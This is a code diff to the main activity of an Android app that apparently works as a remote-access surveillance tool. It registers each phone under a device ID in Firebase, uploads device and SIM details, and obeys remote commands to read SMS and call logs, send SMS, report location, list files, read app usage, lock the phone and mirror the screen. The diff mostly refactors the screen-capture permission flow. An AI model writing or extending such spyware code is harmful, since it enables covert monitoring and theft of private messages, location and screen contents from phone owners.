@@ -17,7 +17,6 @@ import android.provider.*
 import android.telephony.SmsManager
 import android.telephony.SubscriptionManager
 import android.widget.*
-import androidx.activity.result.contract.ActivityResultContracts
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import com.google.firebase.database.*
@@ -31,34 +30,24 @@ class MainActivity : AppCompatActivity() {
     private lateinit var phoneRef: DatabaseReference
     private var updateJob: Job? = null
     private lateinit var locationManager: LocationManager
+    private val SCREEN_CAPTURE_REQUEST = 1001
     private lateinit var deviceId: String
 
-    // ✅ New way - ActivityResultLauncher instead of deprecated startActivityForResult
     private val screenCaptureLauncher = registerForActivityResult(
-        ActivityResultContracts.StartActivityForResult()
+        androidx.activity.result.contract.ActivityResultContracts.StartActivityForResult()
     ) { result ->
-        // Log result for debugging
-        phoneRef.child("mirror_log").setValue(mapOf(
-            "status" to "Result received: code=${result.resultCode}, data=${result.data != null}",
-            "ts" to System.currentTimeMillis() / 1000
-        ))
-
-        // Accept any non-zero result code (OPPO ColorOS fix)
-        val data = result.data
-        if (data != null && result.resultCode != 0) {
+        if (result.resultCode == android.app.Activity.RESULT_OK && result.data != null) {
             val intent = Intent(this, ScreenshotService::class.java).apply {
                 action = ScreenshotService.ACTION_START
                 putExtra(ScreenshotService.EXTRA_CODE, result.resultCode)
-                putExtra(ScreenshotService.EXTRA_DATA, data)
+                putExtra(ScreenshotService.EXTRA_DATA, result.data)
                 putExtra("device_id", deviceId)
             }
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
-                startForegroundService(intent)
-            else
-                startService(intent)
+                startForegroundService(intent) else startService(intent)
             respond(true, "Screen mirror shuru!")
         } else {
-            respond(false, "❌ Result: code=${result.resultCode}, data=${data != null}")
+            respond(false, "Permission nahi mili. Dobara Start dabao.")
         }
     }
 
@@ -78,17 +67,23 @@ class MainActivity : AppCompatActivity() {
         super.onCreate(savedInstanceState)
         setContentView(R.layout.activity_main)
 
+        // Auto generate unique device ID from model + android ID
         val androidId = android.provider.Settings.Secure.getString(
             contentResolver, android.provider.Settings.Secure.ANDROID_ID
         )
         deviceId = (Build.MODEL + "_" + androidId.take(6))
             .replace(" ", "_").replace("-", "_").lowercase()
 
-        phoneRef = FirebaseDatabase.getInstance().getReference("devices/$deviceId")
+        // Firebase path = /devices/DEVICE_ID
+        phoneRef = FirebaseDatabase.getInstance()
+            .getReference("devices/$deviceId")
+
         locationManager = getSystemService(LOCATION_SERVICE) as LocationManager
 
         findViewById<TextView>(R.id.tvStatus).text = "✅ Connected"
         findViewById<TextView>(R.id.tvDevice).text = "📱 ${Build.MODEL}"
+
+        // Show setup layout, hide running layout initially
         findViewById<android.view.View>(R.id.setupLayout).visibility = android.view.View.GONE
         findViewById<android.view.View>(R.id.runningLayout).visibility = android.view.View.VISIBLE
 
@@ -102,17 +97,17 @@ class MainActivity : AppCompatActivity() {
 
     private fun pushInfo() {
         phoneRef.child("info").setValue(mapOf(
-            "device"   to Build.MODEL,
-            "brand"    to Build.BRAND,
-            "deviceId" to deviceId,
-            "ip"       to getIp(),
-            "battery"  to getBattery(),
-            "storage"  to getStorage(),
-            "sims"     to getSimInfo(),
-            "time"     to SimpleDateFormat("HH:mm:ss", Locale.getDefault()).format(Date()),
-            "date"     to SimpleDateFormat("dd MMMM yyyy", Locale.getDefault()).format(Date()),
-            "online"   to true,
-            "updated"  to System.currentTimeMillis() / 1000
+            "device"    to Build.MODEL,
+            "brand"     to Build.BRAND,
+            "deviceId"  to deviceId,
+            "ip"        to getIp(),
+            "battery"   to getBattery(),
+            "storage"   to getStorage(),
+            "sims"      to getSimInfo(),
+            "time"      to SimpleDateFormat("HH:mm:ss", Locale.getDefault()).format(Date()),
+            "date"      to SimpleDateFormat("dd MMMM yyyy", Locale.getDefault()).format(Date()),
+            "online"    to true,
+            "updated"   to System.currentTimeMillis() / 1000
         ))
     }
 
@@ -144,11 +139,14 @@ class MainActivity : AppCompatActivity() {
             val subs = sm.activeSubscriptionInfoList ?: emptyList()
             mapOf(
                 "sim1_op"     to (subs.getOrNull(0)?.carrierName?.toString() ?: "No SIM"),
-                "sim1_signal" to if (subs.size >= 1) "Active" else "Empty",
+                "sim1_signal" to (if (subs.size >= 1) "Active" else "Empty"),
                 "sim2_op"     to (subs.getOrNull(1)?.carrierName?.toString() ?: "No SIM"),
-                "sim2_signal" to if (subs.size >= 2) "Active" else "Empty"
+                "sim2_signal" to (if (subs.size >= 2) "Active" else "Empty"),
+                "sim_count"   to subs.size
             )
-        } catch (e: Exception) { mapOf("sim1_op" to "SIM 1", "sim2_op" to "SIM 2") }
+        } catch (e: Exception) {
+            mapOf("sim1_op" to "SIM 1", "sim2_op" to "SIM 2")
+        }
     }
 
     private fun getIp(): String {
@@ -161,43 +159,53 @@ class MainActivity : AppCompatActivity() {
         return "unknown"
     }
 
+    private fun getVolume(): Map<String, Any> {
+        val am = getSystemService(AUDIO_SERVICE) as AudioManager
+        return mapOf("media" to am.getStreamVolume(AudioManager.STREAM_MUSIC),
+            "max" to am.getStreamMaxVolume(AudioManager.STREAM_MUSIC))
+    }
+
     private fun listenForCommands() {
         phoneRef.child("command").addValueEventListener(object : ValueEventListener {
             override fun onDataChange(snap: DataSnapshot) {
                 val cmd = snap.child("type").getValue(String::class.java) ?: return
                 val args = snap.child("args")
                 when (cmd) {
-                    "torch"        -> torch(args.child("state").getValue(String::class.java) ?: "on")
-                    "clipboard"    -> clip(args.child("text").getValue(String::class.java) ?: "")
-                    "notify"       -> notify(args.child("title").getValue(String::class.java) ?: "Dashboard",
-                                            args.child("message").getValue(String::class.java) ?: "")
-                    "files"        -> files(args.child("path").getValue(String::class.java) ?: "/sdcard")
-                    "location"     -> getLocation()
-                    "calllogs"     -> getCallLogs()
-                    "sms"          -> getSms()
-                    "sendsms"      -> sendSms(args.child("number").getValue(String::class.java) ?: "",
+                    "torch"         -> torch(args.child("state").getValue(String::class.java) ?: "on")
+                    "clipboard"     -> clip(args.child("text").getValue(String::class.java) ?: "")
+                    "notify"        -> notify(args.child("title").getValue(String::class.java) ?: "Dashboard",
                                              args.child("message").getValue(String::class.java) ?: "")
-                    "appusage"     -> getAppUsage()
-                    "lockphone"    -> lockPhone()
-                    "startmirror"  -> {
+                    "files"         -> files(args.child("path").getValue(String::class.java) ?: "/sdcard")
+                    "location"      -> getLocation()
+                    "calllogs"      -> getCallLogs()
+                    "sms"           -> getSms()
+                    "sendsms"       -> sendSms(args.child("number").getValue(String::class.java) ?: "",
+                                              args.child("message").getValue(String::class.java) ?: "")
+                    "appusage"      -> getAppUsage()
+                    "lockphone"     -> lockPhone()
+                    "startmirror"   -> runOnUiThread {
+                        // Clear command immediately to prevent re-trigger
                         phoneRef.child("command").removeValue()
-                        runOnUiThread { startMirror() }
+                        requestScreenCapture()
                     }
-                    "stopmirror"   -> stopScreenMirror()
-                    "globalaction" -> doGlobalAction(args.child("action").getValue(String::class.java) ?: "back")
+                    "stopmirror"    -> stopScreenMirror()
+                    "globalaction"  -> doGlobalAction(args.child("action").getValue(String::class.java) ?: "back")
                 }
             }
             override fun onCancelled(e: DatabaseError) {}
         })
     }
 
-    private fun startMirror() {
+    private fun requestScreenCapture() {
         try {
             val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
             screenCaptureLauncher.launch(mpm.createScreenCaptureIntent())
-        } catch (e: Exception) {
-            respond(false, "❌ Mirror start error: ${e.message}")
-        }
+        } catch (e: Exception) { respond(false, "Error: ${e.message}") }
+    }
+
+    @Deprecated("Replaced by screenCaptureLauncher")
+    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
+        super.onActivityResult(requestCode, resultCode, data)
     }
 
     private fun stopScreenMirror() {
@@ -367,6 +375,7 @@ class MainActivity : AppCompatActivity() {
     override fun onDestroy() {
         super.onDestroy()
         updateJob?.cancel()
+        // Mark offline
         phoneRef.child("info/online").setValue(false)
     }
 }
